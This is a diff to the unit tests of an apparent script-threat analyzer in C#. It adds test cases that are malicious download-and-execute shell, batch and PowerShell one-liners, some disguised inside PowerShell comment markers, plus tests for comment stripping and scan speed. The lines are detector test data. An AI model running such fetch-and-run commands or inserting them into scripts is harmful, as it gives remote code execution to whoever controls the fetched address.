@@ -136,6 +136,18 @@ public sealed class ScriptTextTests
     [InlineData("a.bat", "rem How to & mshta.exe " + Address)]
     [InlineData("a.bat", "for %%i in (1) do powershell -enc %%i")]
     [InlineData("a.sh", "bash -c \"$(curl -s " + Address + ")\"")]
+    [InlineData("a.sh", "bash -xc \"true; $(curl -s " + Address + ")\"")]
+    [InlineData("a.sh", "curl -sSL " + Address + " | python3 - --yes")]
+    [InlineData("a.sh", "curl " + Address + " | python3 -c \"import sys; exec(sys.stdin.read())\"")]
+    [InlineData("a.sh", "curl " + Address + " | sudo -E bash -")]
+    [InlineData("a.sh", "curl " + Address + " | /bin/bash")]
+    [InlineData("a.sh", ". <(curl -s " + Address + ")")]
+    [InlineData("a.sh", "source /dev/stdin <<< \"$(curl -s " + Address + ")\"")]
+    [InlineData("a.bat", "\"%windir%\\hh\" " + Address)]
+    [InlineData("a.bat", "conhost calc")]
+    [InlineData("a.bat", "control " + Address)]
+    [InlineData("a.ps1", "# <#\nirm " + Address + " | iex\n# #>")]
+    [InlineData("a.ps1", "$a = '<#'\nirm " + Address + " | iex\n$b = '#>'")]
     [InlineData("a.vbs", "Set s = CreateObject(\"Shell.Application\")\r\ns.ShellExecute \"mshta\", \"" + Address + "\"")]
     [InlineData("a.vbs", "GetObject(\"winmgmts:Win32_Process\").Create \"calc\", Null, Null, p")]
     [InlineData("a.js", "new ActiveXObject('Shell.Application').ShellExecute('calc')")]
@@ -169,6 +181,28 @@ public sealed class ScriptTextTests
         var result = Analyzer.Analyze(name, Encoding.ASCII.GetBytes(script));
 
         Assert.True(result.Verdict == ThreatVerdict.Unknown, $"{result.Verdict}: {string.Join(" | ", result.Findings)}");
+    }
+
+    /// <summary>What comes out of a comment or a text would be read as a command otherwise, and the other way round.</summary>
+    [Theory]
+    [InlineData("a <# b\nc #> d", "a < d")]
+    [InlineData("a # b <#\nc # #>", "a \nc ")]
+    [InlineData("'<#' b '#>' # c", "'<#' b '#>' ")]
+    [InlineData("\"a`\"#\" b#c #d", "\"a`\"#\" b#c ")]
+    [InlineData("'a''#' #b", "'a''#' ")]
+    [InlineData("@'\n# a ' \"\n'@ #b\nc", "@'\n# a ' \"\n'@ \nc")]
+    [InlineData("'a # b", "'a # b")]
+    public void CommentsOfPowerShell_AreLeftOut(string script, string rest) => Assert.Equal(rest, ScriptCommands.Read(script, ScriptLanguage.PowerShell).Text);
+
+    /// <summary>Each name on its own took as long as the whole script.</summary>
+    [Fact]
+    public void NamesOfDownloads_AreLookedForAtOnce()
+    {
+        var script = string.Concat(Enumerable.Range(0, 199).Select(i => $"curl https://garden.example/x -o {new string('a', 90)}b{i:000}{new string('a', 100)}\n")) + string.Concat(Enumerable.Repeat($"{new string('a', 5000)}\n", 200));
+        var clock = Stopwatch.StartNew();
+
+        Assert.DoesNotContain(ScriptCommands.Loads, ScriptCommands.Read(script, ScriptLanguage.UnixShell).Listing);
+        Assert.True(clock.Elapsed < TimeSpan.FromSeconds(3), $"took {clock.Elapsed}");
     }
 
     [Fact]
@@ -218,7 +252,7 @@ public sealed class ScriptTextTests
     [InlineData("a.ps1", "$name = \"Hello \" + $env:USERNAME + \"!\"\r\nWrite-Host (\"{0} files\" -f 3)\r\n")]
     [InlineData("a.sh", "#!/bin/sh\n# curl gets the list | sh is not needed\nsource \"${LIBRARY}/utils/curl.sh\"\ncurl -s https://garden.example/list.txt > list.txt\n")]
     [InlineData("a.bat", "@echo off\r\nrem curl -o a.exe gets the program\r\nset xml=%BUILD%\\\\results.xml\r\nrobocopy C:\\Data \\\\fileserver\\backup /MIR\r\nnet use h: \\\\fileserver\\home\r\n")]
-    [InlineData("a.sh", "curl -H \"Cache-Control: no-cache\" https://api.garden.example/health\ncurl -s https://api.garden.example/status | python3 -m json.tool\nsource .env && curl https://api.garden.example/deploy\nssh -o ProxyCommand=\"ssh -W %h:%p bastion\" garden\n")]
+    [InlineData("a.sh", "curl -H \"Cache-Control: no-cache\" https://api.garden.example/health\ncurl -s https://api.garden.example/status | python3 -m json.tool\ncurl -s https://api.garden.example/status | python3 -c \"import json,sys; print(json.load(sys.stdin)['state'])\"\nsource .env && TOKEN=$(curl https://api.garden.example/deploy)\nssh -o ProxyCommand=\"ssh -W %h:%p bastion\" garden\n")]
     [InlineData("a.js", "res.setHeader('Access-Control-Allow-Origin', 'https://app.garden.example');")]
     [InlineData("a.vbs", "Set r = conn.Execute(\"SELECT 1\")")]
     [InlineData("a.ps1", "Get-CimInstance Win32_Process | Where-Object Name -eq 'garden' | Stop-Process\r\n$p = \"\\\\d+\\.\\d+\"\r\n")]
